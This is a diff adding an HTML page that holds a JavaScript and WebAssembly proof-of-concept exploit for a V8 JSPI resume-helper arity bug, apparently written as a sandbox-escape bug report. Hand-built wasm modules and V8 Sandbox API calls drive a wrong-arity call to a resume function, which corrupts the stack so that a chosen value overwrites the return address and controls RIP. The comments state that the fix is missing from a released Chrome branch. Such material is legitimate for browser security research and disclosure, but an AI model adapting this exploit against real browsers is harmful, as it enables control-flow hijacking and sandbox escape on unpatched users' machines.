@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>x</title></head>
+<body>
+<script>
+'use strict';
+// JSPI arity bug: NewSharedFunctionInfoForWasmResume sets formal_parameter_count=0 + kDontAdapt
+// Generate_WasmResumeHelper has ret(2*kSystemPointerSize)=ret(16) hardcoded for 1 explicit arg
+// → over-cleans RSP by 8 when called with 0 args → 9-arg follow-up writes float at ret-addr slot
+// Fix: 7f6e1abfad4 / 752405a70a5 — NOT in Chrome 150 (branched 2026-05-04)
+
+if (typeof Sandbox === 'undefined') throw new Error('no Sandbox API');
+
+const mem = new DataView(new Sandbox.MemoryView(0, 0x100000000));
+const kJSPromiseType = Sandbox.getInstanceTypeIdFor('JS_PROMISE_TYPE');
+const kReactionsOff = Sandbox.getFieldOffset(kJSPromiseType, 'reactions_or_result');
+const kPromiseReactionType = Sandbox.getInstanceTypeIdFor('PROMISE_REACTION');
+const kHandlerOff = Sandbox.getFieldOffset(kPromiseReactionType, 'fulfill_handler');
+
+function getPtr(obj) { return (Sandbox.getAddressOf(obj) + 1) >>> 0; }
+function getField(tp, off) { return mem.getUint32(((tp - 1 + off) >>> 0), true); }
+function get_resume(p) {
+  return Sandbox.getObjectAt(getField(getField(getPtr(p), kReactionsOff), kHandlerOff));
+}
+
+// Fiber B: () -> () imports "m"."s" (bsuspend), body: call s; call s
+const bbBytes = new Uint8Array([
+  0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
+  0x01,0x05,0x01,0x60,0x00,0x00,
+  0x02,0x07,0x01,0x01,0x6d,0x01,0x73,0x00,0x00,
+  0x03,0x02,0x01,0x00,
+  0x07,0x05,0x01,0x01,0x66,0x00,0x01,
+  0x0a,0x07,0x01,0x05,0x00,0x10,0x00,0x10,0x00,0x0b,
+]);
+const bp = [];
+function bsuspend() { const p = new Promise(()=>{}); bp.push(p); return p; }
+WebAssembly.promising(new WebAssembly.Instance(
+  new WebAssembly.Module(bbBytes),
+  {m:{s: new WebAssembly.Suspending(bsuspend)}}).exports.f)();
+const resumeB = get_resume(bp[0]);
+
+// Fiber A: imports a(()->externref), i((externref)->()), w((externref)->()), k(()->())
+// func f: call a; call i; call k
+// func warm(externref): local.get 0; call w
+const aaBytes = new Uint8Array([
+  0x00,0x61,0x73,0x6d,0x01,0x00,0x00,0x00,
+  0x01,0x0e,0x03,
+    0x60,0x00,0x01,0x6f,
+    0x60,0x01,0x6f,0x00,
+    0x60,0x00,0x00,
+  0x02,0x19,0x04,
+    0x01,0x6d,0x01,0x61,0x00,0x00,
+    0x01,0x6d,0x01,0x69,0x00,0x01,
+    0x01,0x6d,0x01,0x77,0x00,0x01,
+    0x01,0x6d,0x01,0x6b,0x00,0x02,
+  0x03,0x03,0x02,0x02,0x01,
+  0x07,0x0d,0x02,
+    0x01,0x66,0x00,0x04,
+    0x04,0x77,0x61,0x72,0x6d,0x00,0x05,
+  0x0a,0x12,0x02,
+    0x07,0x00,0x10,0x00,0x10,0x01,0x10,0x03,0x0b,
+    0x05,0x00,0x20,0x00,0x10,0x02,0x0b,
+]);
+const ap = [];
+function asuspend() { const p = new Promise(()=>{}); ap.push(p); return p; }
+let carrier = {};
+let armed = false;
+function sink(x) {
+  if (!armed) return;
+  resumeB();
+  resumeB.call(carrier, x, x, x, x, x, x, x, x, x);
+}
+function warmSink(x) {}
+const aaInst = new WebAssembly.Instance(new WebAssembly.Module(aaBytes), {m:{
+  a: new WebAssembly.Suspending(asuspend),
+  i: sink,
+  w: warmSink,
+  k: new WebAssembly.Suspending(asuspend),
+}});
+for (let i = 0; i < 1001; ++i) aaInst.exports.warm({safe:true});
+WebAssembly.promising(aaInst.exports.f)();
+const resumeA = get_resume(ap[0]);
+
+function stage(f, bad, values) {
+  const x = values[0];
+  if (bad) f(); else f(1);
+  return x;
+}
+function fa(x){} function fb(x){} function fc(x){} function fd(x){} function fe(x){}
+const targets = [fa,fb,fc,fd,fe];
+const benign = new Float64Array(1);
+for (let i = 0; i < 1000; ++i) stage(targets[i%5], !!(i&1), benign);
+stage(fa, false, benign);
+
+armed = true;
+const raw = new BigUint64Array(1);
+const values = new Float64Array(raw.buffer);
+raw[0] = 0x414243444546n;
+stage(resumeA, true, values);
+// WasmResume_A ret(16) over-cleans RSP by 8 → 9th float pushed at return-addr slot
+// RIP = 0x414243444546 → outside sandbox → "## V8 sandbox violation detected!"
+</script>
+</body>
+</html>
